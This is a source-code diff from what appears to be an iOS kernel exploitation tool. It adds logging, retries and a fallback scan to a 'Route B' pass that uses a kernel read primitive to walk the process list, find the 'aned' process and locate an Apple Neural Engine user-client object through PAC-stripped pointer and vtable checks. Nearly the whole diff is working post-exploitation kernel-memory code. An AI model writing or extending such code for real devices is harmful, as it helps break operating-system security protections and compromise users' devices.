@@ -1186,6 +1186,29 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
     return RouteBStripPAC(word);
 }
 
+// Scan one task's field window for an ANE user client. Returns the user
+// client object VA, or 0.
+- (uint64_t)routeBScanTaskForANEClient:(uint64_t)task
+                                   tag:(NSString *)tag {
+    for (NSUInteger off = 0; off <= 0x200; off += 8) {
+        uint64_t ptr = [self routeBReadStrip:task + off];
+        if (!RouteBIsKernelVA(ptr)) continue;
+        uint64_t v0 = 0, v18 = 0;
+        [self routeBReadQword:ptr value:&v0];
+        [self routeBReadQword:ptr + 0x18 value:&v18];
+        if (RouteBVtableHit(v0, kRouteBVtableHintsUC) ||
+            RouteBVtableHit(v0, kRouteBVtableHints) ||
+            RouteBVtableHit(v18, kRouteBVtableHintsUC) ||
+            RouteBVtableHit(v18, kRouteBVtableHints)) {
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ task-scan HIT task=%@ off=0x%02zx uc=%@",
+                tag, KRWHex64(task), off, KRWHex64(ptr)]];
+            return ptr;
+        }
+    }
+    return 0;
+}
+
 - (void)krwRouteBDisarmPassWithTag:(NSString *)tag {
     if (_target.hwxCPUSubtype != 5) {
         [self emit:[NSString stringWithFormat:
@@ -1201,74 +1224,100 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
         @"ROUTE-B %@ start slide=%@ allproc=%@", tag,
         KRWHex64(self.slide), KRWHex64(slideVA)]];
 
-    // 1. allproc walk -> aned.
+    // 1. allproc walk -> aned by p_comm. Per-proc logging (the release-64
+    //    run found 401 procs and zero matches -- either p_comm moved or a
+    //    read failed mid-list; the log tells which). One retry per read.
     uint64_t head = slideVA;
     uint64_t entry = [self routeBReadStrip:head + kRouteBProcListOff];
-    NSUInteger procCount = 0;
+    NSUInteger procCount = 0, commFail = 0;
     uint64_t anedProc = 0;
     while (entry && entry != head && procCount < 4096) {
         char comm[17] = {0};
-        if ([self readAtAddress:entry + kRouteBProcCommOff output:comm
-                           size:16 error:NULL] &&
-            memcmp(comm, "aned", 4) == 0) {
+        BOOL ok = [self readAtAddress:entry + kRouteBProcCommOff
+                               output:comm size:16 error:NULL];
+        if (!ok) {
+            memset(comm, 0, sizeof(comm));
+            ok = [self readAtAddress:entry + kRouteBProcCommOff
+                              output:comm size:16 error:NULL];
+            commFail += 1;
+        }
+        if (ok && memcmp(comm, "aned", 4) == 0) {
             anedProc = entry;
             break;
         }
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ proc#%lu %@ comm=\"%c%c%c%c\" %02x%02x%02x%02x%@",
+            tag, (unsigned long)procCount, KRWHex64(entry),
+            comm[0] ? comm[0] : \'.\', comm[1] ? comm[1] : \'.\',
+            comm[2] ? comm[2] : \'.\', comm[3] ? comm[3] : \'.\',
+            (uint8_t)comm[0], (uint8_t)comm[1],
+            (uint8_t)comm[2], (uint8_t)comm[3],
+            ok ? @"" : @" READFAIL"]];
         uint64_t next = [self routeBReadStrip:entry + kRouteBProcListOff];
+        if (!next) next = [self routeBReadStrip:entry + kRouteBProcListOff];
         if (next == entry) break;
         entry = next;
         procCount += 1;
-    }
-    if (!anedProc) {
-        [self emit:[NSString stringWithFormat:
-            @"ROUTE-B %@ FAIL no aned after %lu procs", tag,
-            (unsigned long)procCount]];
-        return;
+        if ((procCount & 63) == 0) {
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ progress procs=%lu commFail=%lu", tag,
+                (unsigned long)procCount, (unsigned long)commFail]];
+        }
     }
     [self emit:[NSString stringWithFormat:
-        @"ROUTE-B %@ aned proc=%@ after %lu", tag, KRWHex64(anedProc),
-        (unsigned long)procCount]];
+        @"ROUTE-B %@ aned-comm %s after %lu procs (commFail=%lu)", tag,
+        anedProc ? "HIT" : "MISS", (unsigned long)procCount,
+        (unsigned long)commFail]];
 
-    // 2. task (PAC-signed at 0x10).
-    uint64_t task = [self routeBReadStrip:anedProc + kRouteBProcTaskOff];
-    if (!RouteBIsKernelVA(task)) {
-        [self emit:[NSString stringWithFormat:
-            @"ROUTE-B %@ FAIL task read %@ not canonical", tag,
-            KRWHex64(task)]];
-        return;
-    }
-    [self emit:[NSString stringWithFormat:@"ROUTE-B %@ task=%@",
-        tag, KRWHex64(task)]];
-
-    // 3. io-table scan: task+0x00..0x200; for each canonical kernel
-    //    pointer P, check P and P+0x18 for the ANE user-client vptr.
+    // 2. task + ANE user client. Primary: the aned proc. Fallback: scan
+    //    every proc's task (p_comm may not be 0x34 on this build).
     uint64_t uc = 0;
-    NSUInteger taskOff = 0, objOff = 0;
-    for (NSUInteger off = 0; off <= 0x200 && !uc; off += 8) {
-        uint64_t ptr = [self routeBReadStrip:task + off];
-        if (!RouteBIsKernelVA(ptr)) continue;
-        uint64_t v0 = 0, v18 = 0;
-        [self routeBReadQword:ptr value:&v0];
-        [self routeBReadQword:ptr + 0x18 value:&v18];
-        if (RouteBVtableHit(v0, kRouteBVtableHintsUC) ||
-            RouteBVtableHit(v0, kRouteBVtableHints)) {
-            uc = ptr; taskOff = off; objOff = 0;
-        } else if (RouteBVtableHit(v18, kRouteBVtableHintsUC) ||
-                   RouteBVtableHit(v18, kRouteBVtableHints)) {
-            uc = ptr; taskOff = off; objOff = 0x18;
+    if (anedProc) {
+        uint64_t task = [self routeBReadStrip:anedProc + kRouteBProcTaskOff];
+        if (RouteBIsKernelVA(task)) {
+            uc = [self routeBScanTaskForANEClient:task tag:tag];
+        } else {
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ FAIL task read %@ not canonical", tag,
+                KRWHex64(task)]];
         }
-        if (uc) break;
     }
     if (!uc) {
         [self emit:[NSString stringWithFormat:
-            @"ROUTE-B %@ FAIL no ANE user client in task+0..0x200", tag]];
+            @"ROUTE-B %@ fallback: task-scanning all procs", tag]];
+        entry = [self routeBReadStrip:head + kRouteBProcListOff];
+        NSUInteger scanned = 0;
+        while (entry && entry != head && scanned < 4096) {
+            uint64_t task =
+                [self routeBReadStrip:entry + kRouteBProcTaskOff];
+            if (RouteBIsKernelVA(task)) {
+                scanned += 1;
+                uc = [self routeBScanTaskForANEClient:task tag:tag];
+                if (uc) {
+                    [self emit:[NSString stringWithFormat:
+                        @"ROUTE-B %@ fallback HIT proc=%@ (scanned %lu)",
+                        tag, KRWHex64(entry), (unsigned long)scanned]];
+                    break;
+                }
+            }
+            uint64_t next = [self routeBReadStrip:entry + kRouteBProcListOff];
+            if (next == entry) break;
+            entry = next;
+            if (BulkElapsedMilliseconds(passStart) > 18000) {
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ fallback budget exhausted (%lu scanned)",
+                    tag, (unsigned long)scanned]];
+                break;
+            }
+        }
+    }
+    if (!uc) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ FAIL no ANE user client found", tag]];
         return;
     }
-    [self emit:[NSString stringWithFormat:
-        @"ROUTE-B %@ uc=%@ via task+0x%02zx (obj@+0x%02zx)", tag,
-        KRWHex64(uc), taskOff, objOff]];
 
-    // 4. hints chain: uc+0x80 -> hints -> +0x80 -> container.
+    // 3. hints chain: uc+0x80 -> hints -> +0x80 -> container.
     uint64_t hints = [self routeBReadStrip:uc + 0x80];
     uint64_t container = hints ? [self routeBReadStrip:hints + 0x80] : 0;
     if (!RouteBIsKernelVA(hints) || !RouteBIsKernelVA(container)) {
@@ -1292,7 +1341,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
         return;
     }
 
-    // 5. node walk. Slots are node pointers (may chain via +0x00 on
+    // 4. node walk. Slots are node pointers (may chain via +0x00 on
     //    collision -- followed one level).
     const size_t resourceOffsets[] = {0x08, 0x10, 0x20, 0x28, 0x30};
     NSUInteger nodeCount = 0, resCount = 0, bandHits = 0, repairs = 0;
